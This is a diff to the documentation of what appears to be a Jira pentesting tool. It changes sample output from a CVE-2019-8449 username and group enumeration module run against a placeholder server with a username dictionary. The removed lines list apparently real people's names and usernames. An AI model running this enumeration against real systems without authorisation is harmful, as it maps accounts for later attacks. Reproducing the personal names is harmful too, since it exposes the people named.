@@ -11,21 +11,18 @@ python3 j-pwn.py --single http://JIRASRVER --module cve_2019_8449_brute --dict .
      
 [INFO] Running module cve_2019_8449_brute with dictionary ../jira.users.txt
 INFO: Total usernames to check: 43
-+ Valid username found: pkaushik
-    - HTML: Purusottam Kaushik (<strong>pkaushik</strong>)
-    - Display Name: Purusottam Kaushik
-+ Valid username found: credmon
-    - HTML: Leah Albino (<strong>credmon</strong>)
-    - Display Name: Leah Albino
-INFO: Groups matching 'admin':
-    - Group Name: administrators
-    - Group Name: system-administrators
-...
+INFO: Groups matching 'developers':
+    - Group Name: developers
+INFO: Groups matching 'users':
+    - Group Name: users
++ Valid username found: sysadmin
+    - HTML: System Administrator (<strong>sysadmin</strong>)
+    - Display Name: System Administrator
+
 + Vulnerabilities Found:
-+ [CVE-2019-8449 | Username Enumeration] Valid username found: pkaushik
-+ [CVE-2019-8449 | Username Enumeration] Valid username found: credmon
-+ [CVE-2019-8449 | Username Enumeration] Valid Group Name found: administrators
-+ [CVE-2019-8449 | Username Enumeration] Valid Group Name found: system-administrators
++ [CVE-2019-8449 | Username Enumeration] Valid Group Name found: developers
++ [CVE-2019-8449 | Username Enumeration] Valid Group Name found: users
++ [CVE-2019-8449 | Username Enumeration] Valid username found: sysadmin
 ```
 
 Notes:
